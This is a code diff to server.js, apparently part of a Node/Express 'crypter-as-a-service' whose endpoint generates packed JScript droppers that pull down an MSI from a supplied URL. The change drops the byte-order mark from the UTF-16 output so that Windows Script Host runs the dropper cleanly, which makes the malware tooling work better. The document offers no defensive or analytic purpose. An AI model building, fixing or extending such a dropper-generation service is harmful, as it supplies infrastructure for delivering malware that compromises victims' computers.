@@ -1,5 +1,7 @@
 // server.js — morphing crypter-as-a-service, Node 18+, Express 4
-// Outputs UTF-16 LE with BOM so Windows Script Host (cscript/wscript) compiles cleanly.
+// Routes: GET / (landing), POST /api/generate (returns ~1.1MB packed dropper)
+// Output: UTF-16 LE without BOM so Windows Script Host compiles cleanly.
+// Env: PORT (Railway injects)
 
 const express = require("express");
 const crypto = require("crypto");
@@ -199,10 +201,9 @@ app.post("/api/generate", (req, res) => {
     const safeName = sanitizeFilename(filename);
     const js = buildDropper(msi_url, safeArgs);
 
-    // Convert to UTF-16 LE with BOM (FF FE) — WSH native encoding, zero BOM confusion
-    const utf16le = Buffer.from(js, "utf16le");
-    const bom = Buffer.from([0xFF, 0xFE]);
-    const payloadBuf = Buffer.concat([bom, utf16le]);
+    // UTF-16 LE WITHOUT BOM — WSH JScript rejects a leading FF FE as an invalid token
+    // at line 1 ("Expected ';'" / 0x800A03EC).
+    const payloadBuf = Buffer.from(js, "utf16le");
 
     res.setHeader("Content-Type", "application/octet-stream");
     res.setHeader("Content-Disposition", `attachment; filename="${safeName}"`);
